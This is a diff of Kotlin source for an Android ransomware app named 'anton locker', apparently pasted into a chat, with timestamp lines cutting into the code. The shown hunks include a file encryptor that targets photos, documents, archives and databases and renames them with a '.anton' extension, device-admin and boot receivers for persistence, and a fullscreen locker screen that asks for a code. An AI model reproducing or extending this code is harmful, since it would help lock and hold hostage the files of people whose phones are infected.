@@ -1,4 +1,4 @@
-[16.12.2026 17:20] 𝕸𝖔𝖓𝖔𝖈𝖍𝖗𝖔𝖒𝖊: package com.anton.locker
+[16.12.2026 18:23] 𝕸𝖔𝖓𝖔𝖈𝖍𝖗𝖔𝖒𝖊: package com.anton.locker
 
 import android.app.admin.DeviceAdminReceiver
 import android.app.admin.DevicePolicyManager
@@ -56,9 +56,9 @@ object Crypto {
 
 object FileCryptor {
     private val TARGET_EXT = setOf(
-        "jpg","jpeg","png","gif","mp4","mov","mp3","wav",
-        "pdf","doc","docx","xls","xlsx","ppt","pptx",
-        "txt","zip","rar","7z","apk","db","sqlite","bak"
+        "jpg", "jpeg", "png", "gif", "mp4", "mov", "mp3", "wav",
+        "pdf", "doc", "docx", "xls", "xlsx", "ppt", "pptx",
+        "txt", "zip", "rar", "7z", "apk", "db", "sqlite", "bak"
     )
     private const val EXT = ".anton"
     private const val MAX = 64L * 1024 * 1024
@@ -90,7 +90,8 @@ object FileCryptor {
         }
         if (enc) {
             if (f.name.endsWith(EXT)) return
-            val dot = f.name.lastIndexOf('.'); if (dot < 0) return
+            val dot = f.name.lastIndexOf('.')
+            if (dot < 0) return
             val ext = f.name.substring(dot + 1).lowercase()
             if (ext !in TARGET_EXT) return
             if (f.length() == 0L || f.length() > MAX) return
@@ -143,24 +144,35 @@ class BootReceiver : BroadcastReceiver() {
 class EyeView(ctx: Context) : View(ctx) {
     private val digits = "0123456789"
     private val rainPaint = Paint(Paint.ANTI_ALIAS_FLAG).apply {
-        typeface = Typeface.MONOSPACE; textSize = 64f
+        typeface = Typeface.MONOSPACE
+        textSize = 64f
     }
     private val small = Paint(Paint.ANTI_ALIAS_FLAG).apply {
-        typeface = Typeface.MONOSPACE; textSize = 28f; color = Color.RED
+        typeface = Typeface.MONOSPACE
+        textSize = 28f
+        color = Color.RED
     }
     private val big = Paint(Paint.ANTI_ALIAS_FLAG).apply {
         typeface = Typeface.create(Typeface.MONOSPACE, Typeface.BOLD)
-        textSize = 56f; color = Color.RED; textAlign = Paint.Align.CENTER
+        textSize = 56f
+        color = Color.RED
+        textAlign = Paint.Align.CENTER
     }
     private val eyePaint = Paint(Paint.ANTI_ALIAS_FLAG).apply {
-        typeface = Typeface.MONOSPACE; textSize = 40f; color = Color.RED
+        typeface = Typeface.MONOSPACE
+        textSize = 40f
+        color = Color.RED
     }
     private val start = SystemClock.uptimeMillis()
     var input: String = ""
-        set(v) { field = v; invalidate() }
+        set(v) {
+            field = v
+            invalidate()
+        }
 
     override fun onDraw(canvas: Canvas) {
-        val w = width.toFloat(); val h = height.toFloat()
+        val w = width.toFloat()
+        val h = height.toFloat()
         canvas.drawColor(Color.BLACK)
         val t = SystemClock.uptimeMillis() - start
         if (t < 2500L) {
@@ -198,15 +210,21 @@ class EyeView(ctx: Context) : View(ctx) {
     private fun drawWordFromDigits(c: Canvas, w: Float, h: Float, word: String, progress: Float) {
         val cell = 14f
         val tp = Paint(Paint.ANTI_ALIAS_FLAG).apply {
-            textSize = 60f; color = Color.RED; textAlign = Paint.Align.CENTER
+[16.12.2026 18:23] 𝕸𝖔𝖓𝖔𝖈𝖍𝖗𝖔𝖒𝖊: textSize = 60f
+            color = Color.RED
+            textAlign = Paint.Align.CENTER
             typeface = Typeface.create(Typeface.MONOSPACE, Typeface.BOLD)
-[16.12.2026 17:20] 𝕸𝖔𝖓𝖔𝖈𝖍𝖗𝖔𝖒𝖊: }
+        }
         val tmp = android.graphics.Bitmap.createBitmap(512, 128, android.graphics.Bitmap.Config.ARGB_8888)
         val tc = Canvas(tmp)
         tc.drawColor(Color.BLACK)
         tc.drawText(word, 256f, 90f, tp)
         val shown = (progress * 100).toInt().coerceIn(0, 100)
-        val dp = Paint().apply { textSize = cell * 1.8f; color = Color.RED; typeface = Typeface.MONOSPACE }
+        val dp = Paint().apply {
+            textSize = cell * 1.8f
+            color = Color.RED
+            typeface = Typeface.MONOSPACE
+        }
         for (y in 0 until tmp.height step 4) {
             for (x in 0 until tmp.width step 4) {
                 if (Color.red(tmp.getPixel(x, y)) < 100) continue
@@ -220,8 +238,10 @@ class EyeView(ctx: Context) : View(ctx) {
     }
 
     private fun drawEye(c: Canvas, w: Float, h: Float, t: Long) {
-        val cx = w / 2; val cy = h / 2 - 40f
-        val rx = w / 2 * 0.7f; val ry = h / 6
+        val cx = w / 2
+        val cy = h / 2 - 40f
+        val rx = w / 2 * 0.7f
+        val ry = h / 6
         val rnd = Random(t / 120)
         for (i in 0 until 360) {
             val a = Math.toRadians(i.toDouble())
@@ -246,7 +266,9 @@ class EyeView(ctx: Context) : View(ctx) {
         val x = (w - boxW) / 2
         val y = h - 160f
         val p = Paint(Paint.ANTI_ALIAS_FLAG).apply {
-            style = Paint.Style.STROKE; strokeWidth = 3f; color = Color.RED
+            style = Paint.Style.STROKE
+            strokeWidth = 3f
+            color = Color.RED
         }
         c.drawRect(x, y, x + boxW, y + 80f, p)
         val txt = input.map { '*' }.joinToString("") + if ((SystemClock.uptimeMillis() / 400) % 2 == 0L) "_" else ""
@@ -267,11 +289,11 @@ class LockerActivity : AppCompatActivity() {
         super.onCreate(savedInstanceState)
         window.setFlags(
             WindowManager.LayoutParams.FLAG_FULLSCREEN or
-            WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON or
-            WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED,
+                WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON or
+                WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED,
             WindowManager.LayoutParams.FLAG_FULLSCREEN or
-            WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON or
-            WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED
+                WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON or
+                WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED
         )
         view = EyeView(this)
         setContentView(view)
